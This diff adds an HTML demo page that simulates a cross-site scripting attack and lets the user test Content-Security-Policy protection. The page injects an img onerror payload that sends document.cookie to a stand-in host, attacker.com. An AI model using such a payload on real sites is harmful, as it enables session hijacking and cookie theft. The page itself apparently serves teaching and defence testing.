@@ -1,0 +1,37 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <!-- Uncomment one of these to test CSP protection -->
+    <!-- <meta http-equiv="Content-Security-Policy" content="script-src 'self'; connect-src 'self'"> -->
+</head>
+<body>
+    <h1>XSS + Cookie Stealing Demo</h1>
+    
+    <h2>Set a test cookie:</h2>
+    <button onclick="document.cookie = 'testCookie=secret123; path=/'">Set Cookie</button>
+    
+    <h2>Testing payload:</h2>
+    <button onclick="runXSS()">Simulate XSS Attack</button>
+    
+    <div id="output"></div>
+    
+    <script>
+        // This simulates what happens when an XSS payload executes
+        function runXSS() {
+            // This is the malicious payload
+            const maliciousCode = `
+                <img src=x onerror="
+                    console.log('Attempting to steal: ' + document.cookie);
+                    fetch('http://attacker.com/steal?cookie=' + document.cookie)
+                    .catch(e => console.log('Blocked! ' + e));
+                ">
+            `;
+            document.getElementById('output').innerHTML = maliciousCode;
+            console.log('XSS payload injected');
+        }
+        
+        // Display current cookies
+        console.log('Current cookies:', document.cookie);
+    </script>
+</body>
+</html>
